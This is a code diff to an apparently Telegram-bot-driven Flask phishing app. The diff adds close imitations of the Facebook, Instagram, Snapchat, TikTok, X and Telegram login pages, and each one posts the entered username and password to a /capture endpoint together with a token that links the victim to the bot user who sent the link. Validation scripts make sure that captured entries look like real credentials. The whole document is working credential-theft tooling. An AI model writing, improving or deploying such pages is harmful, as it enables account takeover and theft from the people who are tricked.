@@ -18,6 +18,7 @@ PLATFORMS = {
     "snapchat":  {"name": "Snapchat",  "color": "#fffc00", "bg": "#fffc00", "logo": "https://upload.wikimedia.org/wikipedia/en/c/c4/Snapchat_logo.svg", "real_url": "https://web.snapchat.com"},
     "telegram":  {"name": "Telegram",  "color": "#0088cc", "bg": "#f5f5f5", "logo": "https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg", "real_url": "https://web.telegram.org"},
     "tiktok":    {"name": "TikTok",    "color": "#fe2c55", "bg": "#000000", "logo": "https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg", "real_url": "https://www.tiktok.com"},
+    "twitter":   {"name": "X (Twitter)", "color": "#1da1f2", "bg": "#ffffff", "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6f/Logo_of_Twitter.svg", "real_url": "https://twitter.com"},
 }
 
 # ================= كود البوت =================
@@ -53,64 +54,165 @@ def ask_victim(m, page):
     kb.add(InlineKeyboardButton("📋 فتح الرابط", url=link))
     bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
-# ================= الصفحة =================
-@app.route("/p/<platform>")
-def show_platform(platform):
-    if platform not in PLATFORMS: return "Not Found", 404
-    info = PLATFORMS[platform]
-    token = request.args.get("t", "")
-    
-    # تصميم الصفحة مع سكربت التحقق
-    html = f"""
-    <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
-    <style>body{{background:{info['bg']};font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0}}
-    .box{{background:#fff;padding:40px;border-radius:8px;width:330px;text-align:center;box-shadow:0 4px 15px rgba(0,0,0,.1)}}
-    .logo{{width:60px;margin-bottom:20px}} input{{width:100%;padding:12px;margin-bottom:10px;border:1px solid #ccc;border-radius:6px;box-sizing:border-box}}
-    button{{width:100%;padding:12px;background:{info['color']};color:#fff;border:none;border-radius:6px;font-weight:bold;cursor:pointer}}
-    .msg{{color:red;font-size:13px;display:none;margin-bottom:10px;font-weight:bold;}}</style></head>
-    <body><div class="box"><img src="{info['logo']}" class="logo">
-    
-    <form method="POST" action="/capture" onsubmit="return validateForm()">
-    
-    <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
-    <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
-    
-    <input type="hidden" name="t" value="{token}">
-    <input type="text" name="user" id="user" placeholder="Email or Phone Number" required>
-    <input type="password" name="pass" id="pass" placeholder="Password" required>
-    <button type="submit">Log In</button>
-    </form></div>
-    
+# ================= تصاميم الصفحات الاحترافية =================
+def get_page_html(platform, info, token):
+    color = info["color"]
+    bg = info["bg"]
+    logo = info["logo"]
+
+    # سكربت التحقق (إيميل صحيح + كلمة سر 8 حروف)
+    js_script = """
     <script>
-    function validateForm() {{
+    function validateForm() {
         var user = document.getElementById("user").value;
         var pass = document.getElementById("pass").value;
         var isValid = true;
-
-        // إخفاء الأخطاء
         document.getElementById("err_user").style.display = "none";
         document.getElementById("err_pass").style.display = "none";
 
-        // التحقق من الإيميل (يحتوي على @) أو رقم هاتف (أرقام فقط)
         var isEmail = user.includes("@");
         var isPhone = /^[0-9]+$/.test(user);
-        
-        if (!isEmail && !isPhone) {{
+        if (!isEmail && !isPhone) {
             document.getElementById("err_user").style.display = "block";
             isValid = false;
-        }}
-
-        // التحقق من كلمة السر (8 حروف أو أكثر)
-        if (pass.length < 8) {{
+        }
+        if (pass.length < 8) {
             document.getElementById("err_pass").style.display = "block";
             isValid = false;
-        }}
-
+        }
         return isValid;
-    }}
-    </script></body></html>
+    }
+    </script>
     """
-    return html
+
+    # تصميم فيسبوك (رسمي جداً)
+    if platform == "facebook":
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Facebook – log in or sign up</title>
+        <style>body{{background:#f0f2f5;font-family:Helvetica, Arial, sans-serif;text-align:center;margin:0;padding-top:50px}}
+        .logo{{width:240px;margin-bottom:20px}} .box{{background:#fff;padding:20px;border-radius:8px;box-shadow:0 2px 4px rgba(0,0,0,.1), 0 8px 16px rgba(0,0,0,.1);width:380px;margin:0 auto;box-sizing:border-box}}
+        input{{width:100%;padding:14px;margin-bottom:12px;border:1px solid #dddfe2;border-radius:6px;font-size:17px;box-sizing:border-box}}
+        button{{width:100%;padding:14px;background:#1877f2;color:#fff;border:none;border-radius:6px;font-size:20px;font-weight:bold;cursor:pointer}}
+        .forgot{{color:#1877f2;font-size:14px;text-decoration:none;display:block;margin-top:15px}}
+        .msg{{color:#f02849;font-size:13px;display:none;margin-bottom:10px;text-align:left;}}</style></head>
+        <body><img src="{logo}" class="logo"><div class="box">
+        <form method="POST" action="/capture" onsubmit="return validateForm()">
+        <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
+        <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
+        <input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" id="user" placeholder="Email address or phone number" required>
+        <input type="password" name="pass" id="pass" placeholder="Password" required>
+        <button type="submit">Log In</button></form>
+        <a href="#" class="forgot">Forgotten password?</a></div>{js_script}</body></html>
+        """
+
+    # تصميم إنستغرام
+    elif platform == "instagram":
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Instagram</title>
+        <style>body{{background:#fafafa;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0}}
+        .box{{background:#fff;border:1px solid #dbdbdb;padding:40px;width:350px;text-align:center;box-sizing:border-box}}
+        .logo{{width:175px;margin-bottom:35px}} input{{width:100%;padding:10px;margin-bottom:6px;border:1px solid #dbdbdb;border-radius:3px;background:#fafafa;font-size:14px;box-sizing:border-box}}
+        button{{width:100%;padding:8px;background:#0095f6;color:#fff;border:none;border-radius:4px;font-weight:bold;margin-top:10px;cursor:pointer}}
+        .forgot{{font-size:12px;color:#00376b;margin-top:15px;display:block;text-decoration:none}}
+        .msg{{color:#ed4956;font-size:12px;margin-bottom:10px;display:none;text-align:left;}}</style></head>
+        <body><div class="box"><img src="{logo}" class="logo">
+        <form method="POST" action="/capture" onsubmit="return validateForm()">
+        <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
+        <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
+        <input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" id="user" placeholder="Phone number, username, or email" required>
+        <input type="password" name="pass" id="pass" placeholder="Password" required>
+        <button type="submit">Log In</button></form>
+        <a href="#" class="forgot">Forgot password?</a></div>{js_script}</body></html>
+        """
+
+    # تصميم سناب شات
+    elif platform == "snapchat":
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Snapchat</title>
+        <style>body{{background:#fffc00;font-family:Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
+        .box{{background:#fff;padding:30px;border-radius:20px;width:340px;text-align:center;box-shadow:0 4px 12px rgba(0,0,0,0.1)}}
+        .logo{{width:80px;margin-bottom:20px}} input{{width:100%;padding:14px;margin-bottom:10px;border:1px solid #ccc;border-radius:8px;background:#f7f7f7;box-sizing:border-box}}
+        button{{width:100%;padding:14px;background:#fffc00;color:#000;border:none;border-radius:25px;font-weight:bold;font-size:16px;cursor:pointer}}
+        .msg{{color:red;font-size:12px;margin-bottom:10px;display:none;text-align:left;}}</style></head>
+        <body><div class="box"><img src="{logo}" class="logo">
+        <form method="POST" action="/capture" onsubmit="return validateForm()">
+        <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
+        <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
+        <input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" id="user" placeholder="Username or Email" required>
+        <input type="password" name="pass" id="pass" placeholder="Password" required>
+        <button type="submit">Log In</button></form></div>{js_script}</body></html>
+        """
+
+    # تصميم تيك توك
+    elif platform == "tiktok":
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>TikTok - Make Your Day</title>
+        <style>body{{background:#000;font-family:Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
+        .box{{background:#121212;padding:40px;border-radius:8px;width:340px;text-align:center;border:1px solid #222}}
+        .logo{{width:130px;margin-bottom:20px;filter:invert(1)}} input{{width:100%;padding:12px;margin-bottom:10px;border:1px solid #333;border-radius:4px;background:#222;color:#fff;box-sizing:border-box}}
+        button{{width:100%;padding:12px;background:#fe2c55;color:#fff;border:none;border-radius:4px;font-weight:bold;font-size:16px;cursor:pointer}}
+        .msg{{color:#fe2c55;font-size:12px;margin-bottom:10px;display:none;text-align:left;}}</style></head>
+        <body><div class="box"><img src="{logo}" class="logo">
+        <form method="POST" action="/capture" onsubmit="return validateForm()">
+        <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
+        <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
+        <input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" id="user" placeholder="Email or username" required>
+        <input type="password" name="pass" id="pass" placeholder="Password" required>
+        <button type="submit">Log in</button></form></div>{js_script}</body></html>
+        """
+
+    # تصميم تويتر X
+    elif platform == "twitter":
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>X. It’s what’s happening</title>
+        <style>body{{background:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
+        .box{{padding:40px;width:340px;text-align:center;box-sizing:border-box}}
+        .logo{{width:50px;margin-bottom:30px}} h2{{font-size:24px;font-weight:bold;margin-bottom:20px}}
+        input{{width:100%;padding:14px;margin-bottom:15px;border:1px solid #ccc;border-radius:4px;box-sizing:border-box;font-size:16px}}
+        button{{width:100%;padding:14px;background:#000;color:#fff;border:none;border-radius:25px;font-weight:bold;font-size:16px;cursor:pointer}}
+        .msg{{color:red;font-size:12px;margin-bottom:10px;display:none;text-align:left;}}</style></head>
+        <body><div class="box"><img src="https://upload.wikimedia.org/wikipedia/commons/5/57/X_logo_2023_%28white%29.png" style="filter:invert(1);" class="logo"><h2>Sign in to X</h2>
+        <form method="POST" action="/capture" onsubmit="return validateForm()">
+        <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
+        <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
+        <input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" id="user" placeholder="Phone, email, or username" required>
+        <input type="password" name="pass" id="pass" placeholder="Password" required>
+        <button type="submit">Next</button></form></div>{js_script}</body></html>
+        """
+
+    # تصميم تيليجرام
+    else:
+        return f"""
+        <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Telegram Web</title>
+        <style>body{{background:#f5f5f5;font-family:Arial,sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;margin:0}}
+        .box{{background:#fff;padding:30px;border-radius:10px;width:340px;text-align:center;box-shadow:0 1px 4px rgba(0,0,0,.1)}}
+        .logo{{width:80px;margin-bottom:20px}} input{{width:100%;padding:12px;margin-bottom:10px;border:1px solid #ccc;border-radius:6px;box-sizing:border-box}}
+        button{{width:100%;padding:12px;background:#0088cc;color:#fff;border:none;border-radius:6px;font-weight:bold;cursor:pointer}}
+        .msg{{color:red;font-size:12px;margin-bottom:10px;display:none;text-align:left;}}</style></head>
+        <body><div class="box"><img src="{logo}" class="logo">
+        <form method="POST" action="/capture" onsubmit="return validateForm()">
+        <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
+        <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
+        <input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" id="user" placeholder="Username or Email" required>
+        <input type="password" name="pass" id="pass" placeholder="Password" required>
+        <button type="submit">Sign In</button></form></div>{js_script}</body></html>
+        """
+
+@app.route("/")
+def home():
+    return "Bot is running!", 200
+
+@app.route("/p/<platform>")
+def show_platform(platform):
+    if platform not in PLATFORMS: return "Not Found", 404
+    token = request.args.get("t", "")
+    return get_page_html(platform, PLATFORMS[platform], token)
 
 @app.route("/capture", methods=["POST"])
 def capture():
